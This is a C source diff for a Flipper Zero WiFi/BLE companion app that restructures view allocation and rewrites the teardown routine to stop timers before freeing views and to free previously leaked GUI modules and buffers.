-    view_set_input_callback(app->ble_info_view, ble_info_input_callback);
-    view_dispatcher_add_view(app->view_dispatcher, bleInfoView, app->ble_info_view);
-
-    // 5Ghost ②: GATT probe result (own Canvas View, reuses ListModel for sel/top scrolling)
-    app->gatt_view = view_alloc();
-    view_set_context(app->gatt_view, app);
-    view_allocate_model(app->gatt_view, ViewModelTypeLocking, sizeof(ListModel));
-    view_set_draw_callback(app->gatt_view, gatt_view_draw_callback);
-    view_set_input_callback(app->gatt_view, gatt_view_input_callback);
-    view_dispatcher_add_view(app->view_dispatcher, gattView, app->gatt_view);
-
-    // 5Ghost ③: raw-advert view (own Canvas View, reuses ListModel for top scrolling)
-    app->ble_raw_view = view_alloc();
-    view_set_context(app->ble_raw_view, app);
-    view_allocate_model(app->ble_raw_view, ViewModelTypeLocking, sizeof(ListModel));
-    view_set_draw_callback(app->ble_raw_view, ble_raw_view_draw_callback);
-    view_set_input_callback(app->ble_raw_view, ble_raw_view_input_callback);
-    view_dispatcher_add_view(app->view_dispatcher, bleRawView, app->ble_raw_view);
-
-    // 5Ghost FUNC-A: station (client) list (own Canvas View, mirrors ble_list_view)
-    app->sta_list_view = view_alloc();
-    view_allocate_model(app->sta_list_view, ViewModelTypeLocking, sizeof(ListModel));
-    view_set_context(app->sta_list_view, app);
-    view_set_draw_callback(app->sta_list_view, sta_list_draw_callback);
-    view_set_input_callback(app->sta_list_view, sta_list_input_callback);
-    view_dispatcher_add_view(app->view_dispatcher, staListView, app->sta_list_view);
-
-    app->info_view = view_alloc();
-    view_set_context(app->info_view, app);
-    view_allocate_model(app->info_view, ViewModelTypeLocking, sizeof(InfoModel));
-    view_set_draw_callback(app->info_view, ghost_info_draw_callback);
-    view_set_input_callback(app->info_view, ghost_info_input_callback);
-    view_dispatcher_add_view(app->view_dispatcher, wifiInfoView, app->info_view);
 
     app->variableList = variable_item_list_alloc();
     view_dispatcher_add_view(
@@ -8105,7 +9154,10 @@ static Ghost5App* app_alloc() {
         uart_helper_set_callback(app->uart_helper, uart_process_line, app);
     }
 
-    app->notif = furi_record_open(RECORD_NOTIFICATION); // 5Ghost task8: scan-indicator LED
+    app->notif = furi_record_open(RECORD_NOTIFICATION);
+    if(!g5_rgb_flipper_led_allowed(&app->rgb_cfg)) {
+        ghost_flipper_led_reset(app);
+    }
     app->timer = furi_timer_alloc(animation_timer_callback, FuriTimerTypePeriodic, app);
     app->splash_timer = furi_timer_alloc(ghost_splash_timer_callback, FuriTimerTypePeriodic, app);
     app->audit_timer = furi_timer_alloc(audit_timer_callback, FuriTimerTypePeriodic, app);
@@ -8113,104 +9165,108 @@ static Ghost5App* app_alloc() {
     return app;
 }
 
-void Ghost5App_wifimenu_callback(void* context, uint32_t index) {
-    FURI_LOG_D(TAG, __func__);
-    UNUSED(context);
-    UNUSED(index);
-}
-
 static void app_free(Ghost5App* app) {
-    FURI_LOG_D(TAG, __func__);
     furi_assert(app);
 
+    // 1. Stop UART ISR and worker thread first so no callback touches app or view_dispatcher.
     uart_helper_free(app->uart_helper);
+    app->uart_helper = NULL;
 
-    view_dispatcher_remove_view(app->view_dispatcher, splashView);
-    view_dispatcher_remove_view(app->view_dispatcher, mainMenuView);
-    view_dispatcher_remove_view(app->view_dispatcher, scannedWifisView);
-    view_dispatcher_remove_view(app->view_dispatcher, bssidTextInputView);
-    view_dispatcher_remove_view(app->view_dispatcher, loadingView);
-    view_dispatcher_remove_view(app->view_dispatcher, wifiInfoView);
-    view_dispatcher_remove_view(app->view_dispatcher, configAttackView);
-    view_dispatcher_remove_view(app->view_dispatcher, evilCredsView);
-    view_dispatcher_remove_view(app->view_dispatcher, aPmacAddresView);
-    view_dispatcher_remove_view(app->view_dispatcher, beaconListView);
-    view_dispatcher_remove_view(app->view_dispatcher, beaconInfoView);
-    view_dispatcher_remove_view(app->view_dispatcher, configAPView);
-    view_dispatcher_remove_view(app->view_dispatcher, helpView);
-    view_dispatcher_remove_view(app->view_dispatcher, popupView);
-    view_dispatcher_remove_view(app->view_dispatcher, handshakeView);
-    view_dispatcher_remove_view(app->view_dispatcher, channelAnalyzerView);
-    view_dispatcher_remove_view(app->view_dispatcher, wifiListView); // 5Ghost P8 UI redesign
-    view_dispatcher_remove_view(app->view_dispatcher, bleListView); // 5Ghost P6
-    view_dispatcher_remove_view(app->view_dispatcher, bleInfoView); // 5Ghost P6
-    view_dispatcher_remove_view(app->view_dispatcher, gattView); // 5Ghost ②
-    view_dispatcher_remove_view(app->view_dispatcher, bleRawView); // 5Ghost ③
-    view_dispatcher_remove_view(app->view_dispatcher, staListView); // 5Ghost FUNC-A
-    view_dispatcher_remove_view(app->view_dispatcher, aboutView); // 5Ghost paged About
-    view_dispatcher_remove_view(app->view_dispatcher, apNameTextInputView);
-    view_dispatcher_remove_view(app->view_dispatcher, apPasswordTextInputView);
+    // 2. Stop and free all timers BEFORE freeing view_dispatcher / views (prevents timer UAF).
+    FuriTimer* timers[] = {app->timer, app->splash_timer, app->audit_timer, app->ssid_timer};
+    for(size_t i = 0; i < COUNT_OF(timers); i++) {
+        if(timers[i]) {
+            furi_timer_stop(timers[i]);
+            furi_timer_free(timers[i]);
+        }
+    }
+
+    // 3. Remove all registered views, then free scene_manager and view_dispatcher.
+    static const Ghost5View kAllViews[] = {
+        splashView,
+        mainMenuView,
+        scannedWifisView,
+        bssidTextInputView,
+        loadingView,
+        wifiInfoView,
+        configAttackView,
+        evilCredsView,
+        aPmacAddresView,
+        beaconListView,
+        beaconInfoView,
+        configAPView,
+        helpView,
+        popupView,
+        handshakeView,
+        channelAnalyzerView,
+        wifiListView,
+        bleListView,
+        bleInfoView,
+        gattView,
+        bleRawView,
+        staListView,
+        aboutView,
+        apNameTextInputView,
+        apPasswordTextInputView,
+    };
+    for(size_t i = 0; i < COUNT_OF(kAllViews); i++) {
+        view_dispatcher_remove_view(app->view_dispatcher, kAllViews[i]);
+    }
 
     scene_manager_free(app->scene_manager);
+    view_dispatcher_free(app->view_dispatcher);
 
-    view_dispatcher_free(app->view_dispatcher); //Some events whre not processed
-
-    notification_message(
-        app->notif, &sequence_reset_rgb); // 5Ghost task8: LED off on any exit path
+    notification_message(app->notif, &sequence_reset_rgb);
     furi_record_close(RECORD_NOTIFICATION);
-    furi_timer_free(app->timer);
-    furi_timer_free(app->splash_timer);
-    if(app->audit_timer) {
-        furi_timer_stop(app->audit_timer);
-        furi_timer_free(app->audit_timer);
-    }
-    if(app->ssid_timer) {
-        furi_timer_stop(app->ssid_timer);
-        furi_timer_free(app->ssid_timer);
-    }
 
-    view_free(app->splash_view);
-    view_free(app->home_view); // 5Ghost UI redesign: custom L1 home (replaced stock Menu)
-    view_free(app->about_view); // 5Ghost paged About
+    // 4. Free all 11 custom Canvas views and all 8 GUI modules (zero per-launch leak).
+    View* views[] = {
+        app->splash_view,
+        app->home_view,
+        app->about_view,
+        app->channel_view,
+        app->list_view,
+        app->ble_list_view,
+        app->ble_info_view,
+        app->gatt_view,
+        app->ble_raw_view,
+        app->sta_list_view,
+        app->info_view,
+    };
+    for(size_t i = 0; i < COUNT_OF(views); i++) {
+        if(views[i]) view_free(views[i]);
+    }
     submenu_free(app->submenu);
-
     text_input_free(app->text_input);
-    text_box_free(app->text_box); // 5Ghost evil-portal redo
-    view_free(app->channel_view); // 5Ghost P8
-    view_free(app->list_view); // 5Ghost P8 UI redesign
-    view_free(app->ble_list_view); // 5Ghost P6
-    view_free(app->ble_info_view); // 5Ghost P6
-    view_free(app->gatt_view); // 5Ghost ②
-    view_free(app->ble_raw_view); // 5Ghost ③
-    view_free(app->sta_list_view); // 5Ghost FUNC-A
-    view_free(app->info_view); // 5Ghost P8 UI redesign
+    text_box_free(app->text_box);
     loading_free(app->loading);
+    widget_free(app->widget);
+    variable_item_list_free(app->variableList);
+    byte_input_free(app->byteInput);
+    popup_free(app->popup);
+
+    // 5. Free dynamic lists and lazily allocated buffers.
     for(int i = 0; i < app->wifiCount; i++) {
-        free(app->wifiList[i].APssid); // free the SSID string
+        free(app->wifiList[i].APssid);
     }
-
-    free(app->wifiList); // free the dynamic array
-    free(app->bleList); // 5Ghost P6: free the BLE dynamic array
-    free(app->staList); // 5Ghost FUNC-A: free the station dynamic array
-    app->wifiList = NULL; // Evitar punteros colgantes
-    app->wifiCount = 0; // Resetear el contador
-    app->rickIndex = 0;
-
-    // 5Ghost P2: backstop free for an unflushed handshake buffer (e.g. user quit mid-capture).
-    if(app->hs_buf) {
-        free(app->hs_buf);
-        app->hs_buf = NULL;
-    }
-
-    free(app->ssidAP); // both are heap buffers now (see app_alloc) — free both
+    free(app->wifiList);
+    if(app->ap_lines) furi_string_free(app->ap_lines);
+    if(app->ap_lines_mutex) furi_mutex_free(app->ap_lines_mutex);
+    if(app->fw_ident_mutex) furi_mutex_free(app->fw_ident_mutex);
+    free(app->bleList);
+    free(app->staList);
+    free(app->hs_buf);
+    free(app->credentials);
+    bleadv_free_slots();
+    free(app->ssidAP);
     free(app->passwordAP);
+
     furi_record_close(RECORD_GUI);
     furi_hal_power_disable_otg();
     free(app);
 }
 
 int32_t ghost5_app(void* p) {
-    FURI_LOG_D(TAG, __func__);
     UNUSED(p);
 
     // SDK: MUST expansion_disable BEFORE furi_hal_serial_control_acquire (uart_helper_alloc).
